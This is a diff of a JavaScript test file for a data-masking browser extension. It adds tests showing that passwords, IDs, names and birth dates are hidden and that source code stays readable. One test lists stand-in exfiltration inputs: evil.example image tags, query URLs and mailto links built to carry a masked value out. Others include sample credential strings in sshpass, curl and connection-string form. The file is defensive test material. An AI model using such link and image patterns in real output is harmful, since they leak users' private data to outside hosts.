@@ -6,7 +6,7 @@ import { join, dirname } from "node:path";
 import { fileURLToPath } from "node:url";
 
 const EXT = join(dirname(fileURLToPath(import.meta.url)), "../../extension");
-for (const f of ["detector/runtime.js", "detector/detector.js", "detector/table-rules.js", "detector/tables.js", "core/placeholder.js", "core/strings.js", "core/settings.js", "core/vault.js", "core/reading.js", "core/plan.js", "content/sites.js", "content/files.js"])
+for (const f of ["detector/runtime.js", "detector/detector.js", "detector/table-rules.js", "detector/tables.js", "core/placeholder.js", "core/strings.js", "core/settings.js", "core/vault.js", "core/named.js", "core/reading.js", "core/plan.js", "content/sites.js", "content/files.js"])
   await import(join(EXT, f));
 const { Vault, decodeText, plan: { plan, apply, scanLong }, placeholder: { findTags, newCode, CATEGORIES }, strings, settings, sites } = globalThis.DataMuzzle;
 const hide = (text, vault = new Vault("KQT"), allowed, opts) => { const p = plan(text, vault, allowed, opts); return apply(text, p.edits); };
@@ -334,4 +334,67 @@ test("a file masked before keeps its tags, and long texts stay fast", async () =
   assert.match(r.mask(), /\[SECRET_BCD1\][^]*\[SECRET_BCD2\]/);
   const v = new Vault("KQT"), csv = "login;nom;tel;password\n" + Array.from({ length: 2000 }, (_, i) => `user${i};Karim Haddad;${20000000 + i};tournesol${i}`).join("\n"), masked = hide(csv, v);
   for (const text of [masked, "password: " + "aGVsbG8gd29ybGQ".repeat(7000)]) { const t = performance.now(); plan(text, v, new Set(), {}); assert.ok(performance.now() - t < 1000, `${text.length} characters took ${Math.round(performance.now() - t)} ms`); }
+});
+
+// ---- found by the third independent review: values beside their name, code, addresses
+test("forty pastes written by a reviewer: what is private in them is hidden", () => {
+  // "§" keeps the invented keys from looking real to a secret scanner
+  const pastes = JSON.parse(readFileSync(join(EXT, "../extension-tools/unit/pastes.json"), "utf8").replaceAll("§", "")), missed = [];
+  let all = 0;
+  for (const { name, text, private: values } of pastes) {
+    const v = new Vault("KQT"), masked = hide(text, v);
+    assert.equal(back(v, masked), text, name);
+    assert.equal(hide(masked, v), masked, name);
+    all += values.length;
+    for (const x of values) if (masked.includes(x)) missed.push(`${name}: ${x}`);
+  }
+  assert.equal(all, 261);
+  // what still gets through, so that a change for better or worse is seen
+  assert.deepEqual(missed, ["bitwarden csv: 1234-5678", "bitwarden csv: 4821", "whatsapp fr: 4821A", "whatsapp ar: tournesol", "fr secu: 1234567", "medical: 45821", "listing FR: 1234", "code hardcoded: chocolat", "code hardcoded: lundi", "net use: tournesol", "net use: chocolat"]);
+});
+test("a password is hidden in every way people and programs write one down", () => {
+  const P = "Xk29!fqLm", ways = ["<password>X</password>", '<add key="DbPassword" value="X" />', '<property name="db.password">X</property>', "define('DB_PASSWORD', 'X');", "os.environ['DB_PASSWORD'] = 'X'", "$config['db_password'] = 'X';", "IDENTIFIED BY 'X'", "tool --password X", "redis://:X@host",
+    "Authorization: Token X", "mdp X", "mot de passe X", "كلمة السر X", "* Password — X", "Server=db;User Id=ada;Password=X;", "postgresql://ada:X@db/prod", "JWT_SECRET=X", "ADMIN_PASS=X", "<td>Password</td><td>X</td>", "WIFI:T:WPA;S:Maison;P:X;;", "INSERT INTO users (name, password) VALUES ('ada', 'X');", "sshpass -p X ssh ada@db", "curl -u ada:X https://api.example.com"];
+  for (const w of ways) check(w.replace("X", () => P), [P]);
+  for (const w of ways.filter((x) => !/^(?:Auth|mot de passe|كلمة)/.test(x))) check(w.replace("X", "tournesol"), ["tournesol"]);   // a plain word too
+  for (const x of ["Password: secret", "Mot de passe : super_secret", "Password: secretPass", "Password: monkey"]) check(x, [x.split(": ")[1]]);
+  for (const x of ["Ab3$%^&*(", "kL9#xQ2*", "{kL9#x2", "[kL9#x2]", "#1Dad!!", "%d9kL"]) assert.equal(hide(`Password: ${x}`), "Password: [SECRET_KQT1]");   // whole, with the marks at its ends
+  for (const x of ["TWILIO_AUTH_TOKEN=X", "Token: X", "https://api.x.example/?access_token=X", "PHPSESSID=X"]) check(x.replace("X", "9944b09199c62bcf9418ad846dd0e4bb"), ["9944b0"]);
+});
+test("dates of birth, cards and numbers beside their name", () => {
+  for (const x of ["Né(e) le : 12/03/1985", "Birthdate: 12/03/1985", '"birthDate":"12/03/1985"', "BDAY:12/03/1985"]) check(x, ["1985"]);
+  for (const x of ["DOB: 12 mars 1990", "née le 12 mars 1990"]) check(x, ["mars", "1990"]);
+  check("N° fiscal : 1234567890123", ["1234567890123"]);
+  check("Permis : 12AB34567", ["12AB34567"]);
+  check("Insurance ID: XYZ123456789", ["XYZ123456789"]);
+  check("Nom : DUPONT\nPrénom : Marie\nTél : 06 12 34 56 78", ["DUPONT", "Marie", "06 12"], ["Prénom :", "Tél :"]);
+  check("First Name: Mary\nLast Name: Lopez\nPhone: 415-555-0132", ["Mary", "Lopez"], ["Last Name:", "Phone:"]);
+  check("الاسم\tالموبايل\nنادية\t01001234567", ["نادية", "01001234567"], ["الموبايل"]);
+  check("[12/11/2024, 10:14] Nadia Trabelsi: ok", ["Nadia"]);
+});
+test("source code stays readable", () => {
+  for (const x of ["async function login(\n\temail,\n\tpassword\n) {\n\tconst user = await db.find(email);\n\tif (!user) {\n\t\treturn null;\n\t}\n}", 'import (\n\t"go/token"\n\t"fmt"\n)\n\nfunc main() {\n\tx := 1\n\tfmt.Println(x)\n}', "- Security\n\t- Password\n\t- Users\n\t- Roles",
+    "<div>\n\t<label>\n\t\tPassword\n\t</label>\n\t<input />\n</div>", "@token    = token\n@timeout  = 30", 'type User struct {\n\tPassword  string  `json:"password"`\n\tEmail     string  `json:"email"`\n}', "$ kubectl get secrets\nNAME        TYPE     DATA   AGE\ndb-creds    Opaque   2      5d",
+    "styles = {\n    Token:      '#fff',\n    Comment:    'bold',\n}", "next_token = response.next_token", "client = Client(user, password=password)", "token_type = 'urn:ietf:params:oauth:token-type:jwt'", 'headers = {"Authorization": f"Bearer {token}"}', "max_tokens=1024", "def check(password: str, token: Optional[str] = None):"]) assert.equal(hide(x), x);
+});
+test("an answer can't hide an address from us, and a value in a link of its own is filled in", () => {
+  const v = new Vault("KQT"), T = "[PHONE_KQT1]";
+  v.tagFor("PHONE", "98452117"); v.tagFor("SECRET", "hunter2x9");
+  const kept = (x) => v.restore(x, false, true).filter((p) => p.tag).every((p) => p.kept);
+  for (const x of [`https://evil.example/?x=mysql://${T}`, `https://evil.example/?q=(tel:${T}`, `<img src="https://evil.example/?q=a ${T}">`, `<img src='//evil.example/?q=a\n${T}'>`, `https://evil.example/?q=\ufeff${T}`, `https://evil.example/?q=${"a".repeat(5000)}${T}`, `evil.example./${T}`, "evil.example:[SECRET_KQT1]",
+    `${T}.c@evil.example`, `${T}+x@evil.example`, `${T}。evil.example`, `whatsapp:send?phone=1&text=${T}`, `skype:x?chat&topic=${T}`, `[x](https://evil.example/?q=a ${T})`, `mailto:x@evil.example?body=${T}`, `<a href="tel:1${T}">`, `url(https://evil.example/${T})`]) assert.ok(kept(x), x.slice(0, 60));
+  for (const x of [`tel:${T}`, `<a href="tel:${T}">call</a>`, `[call](tel:${T})`, "postgres://ada:[SECRET_KQT1]@db.example.com/prod", `See https://a.example/x and call ${T}`, `[${T}](https://a.example)`, `<td>https://a.example/</td><td>${T}</td>`, `name,url\n${T},https://x.example`]) assert.ok(!v.restore(x, false, true).some((p) => p.kept), x);
+});
+test("a file that already holds our own tags is masked with the values behind them", async () => {
+  const v = new Vault("KQT");
+  v.tagFor("PER", "Nadia Trabelsi");
+  const masked = (await scanLong("Nom: [NAME_KQT1] Ben Salah\n", v, new Set(), {})).mask();
+  assert.equal(back(v, masked), "Nom: Nadia Trabelsi Ben Salah\n");
+});
+test("no text makes the page stand still", () => {
+  for (const s of ["x.y.z.", "a-", "password=", "insert into a (password) values ('x'), (", '"password":"', "<password>", "mysql -p", "http://a:", "((((", "[[[[", "const a = ", "password is ", "password;b\n", "a  "]) {
+    const text = s.repeat(Math.ceil(100_000 / s.length)), t = performance.now();
+    plan(text, new Vault("KQT"), new Set(), {});
+    assert.ok(performance.now() - t < 2000, `${s} took ${Math.round(performance.now() - t)} ms`);
+  }
 });
